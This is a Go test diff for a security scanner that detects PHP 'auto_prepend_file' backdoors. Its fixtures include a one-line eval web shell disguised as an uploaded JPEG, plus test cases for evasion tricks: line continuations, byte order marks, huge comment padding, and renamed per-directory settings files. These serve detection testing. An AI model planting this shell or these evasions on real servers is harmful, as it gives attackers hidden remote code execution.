@@ -159,3 +159,67 @@ func TestPrependPackagedIniSkipped(t *testing.T) {
 		t.Errorf("no Verify command mentions the odd name:\n%s", checktest.Dump(got))
 	}
 }
+
+// Ways of writing the setting so that a line-by-line reader misses it.
+func TestPrependEvasion(t *testing.T) {
+	shell := `<?php @eval($_POST["k"]); ?>`
+	const pic = "/var/www/html/uploads/x.jpg"
+	cases := []struct {
+		name, file, content string
+		extra               map[string]string
+	}{
+		{"htaccess line continuation", "/var/www/html/.htaccess", "php_value \\\n  auto_prepend_file \\\n  uploads/x.jpg\n", nil},
+		{"htaccess continuation CRLF", "/var/www/html/.htaccess", "php_value auto_prepend_file \\\r\n " + pic + "\r\n", nil},
+		{"byte order mark", "/var/www/html/.user.ini", "\xef\xbb\xbfauto_prepend_file\t=\t" + pic + "\r\n", nil},
+		{"windows line ends", "/var/www/html/.user.ini", "; settings\r\nauto_prepend_file = " + pic + "\r\n", nil},
+		{"windows line ends htaccess", "/var/www/html/.htaccess", "RewriteEngine On\r\nphp_value auto_prepend_file " + pic + "\r\n", nil},
+		{"padded with comments", "/var/www/html/.user.ini", strings.Repeat(";", 3<<20) + "\nauto_prepend_file = " + pic + "\n", nil},
+		{"padded htaccess", "/var/www/html/.htaccess", strings.Repeat("# padding\n", 300000) + "php_value auto_prepend_file " + pic + "\n", nil},
+		{"renamed user.ini", "/var/www/html/.config.ini", "auto_prepend_file = " + pic + "\n",
+			map[string]string{"/etc/php/8.2/fpm/php.ini": defaultPHPIni + "user_ini.filename = \".config.ini\"\n"}},
+		{"renamed user.ini by pool", "/var/www/html/site.cfg", "auto_prepend_file = uploads/x.jpg\n",
+			map[string]string{"/etc/php/8.2/fpm/pool.d/www.conf": defaultPool + "php_admin_value[user_ini.filename] = site.cfg\n"}},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			fs := checktest.NewFS(t)
+			fs.File("/var/www/html/index.php", "<?php echo 'hi';\n", 0o644)
+			fs.File(pic, shell, 0o644)
+			fs.File(c.file, c.content, 0o644)
+			for p, content := range c.extra {
+				fs.File(p, content, 0o644)
+			}
+			got := checktest.Run(t, Check{}, fs.Context())
+			for _, g := range got {
+				if g.Path == c.file && g.Severity == check.Suspicious && strings.HasPrefix(g.Key, "php:") && strings.Contains(g.Title, pic) {
+					return
+				}
+			}
+			t.Fatalf("want a Suspicious finding about %s in %s, got:\n%s", pic, c.file, checktest.Dump(got))
+		})
+	}
+}
+
+// A per-directory settings file too large to read is reported, not skipped.
+func TestPrependSettingsFileTooLarge(t *testing.T) {
+	fs := checktest.NewFS(t)
+	fs.File("/var/www/html/index.php", "<?php echo 'hi';\n", 0o644)
+	fs.File("/var/www/html/.user.ini", strings.Repeat(";", int(maxSettings)+10)+"\nauto_prepend_file = /var/www/html/a.php\n", 0o644)
+	got := checktest.Run(t, Check{}, fs.Context())
+	f := checktest.Want(t, got, check.Review, "/var/www/html/.user.ini")
+	if !strings.Contains(f.Title, "too large") {
+		t.Errorf("title: %s", f.Title)
+	}
+}
+
+// A file named like a renamed settings file is not read as one unless PHP
+// is told to.
+func TestOtherIniNamesAreNotSettings(t *testing.T) {
+	fs := checktest.NewFS(t)
+	fs.File("/var/www/html/index.php", "<?php echo 'hi';\n", 0o644)
+	fs.File("/var/www/html/.config.ini", "auto_prepend_file = /var/www/html/uploads/x.jpg\n", 0o644)
+	got := checktest.Run(t, Check{}, fs.Context())
+	if len(got) != 0 {
+		t.Errorf("want nothing, got:\n%s", checktest.Dump(got))
+	}
+}
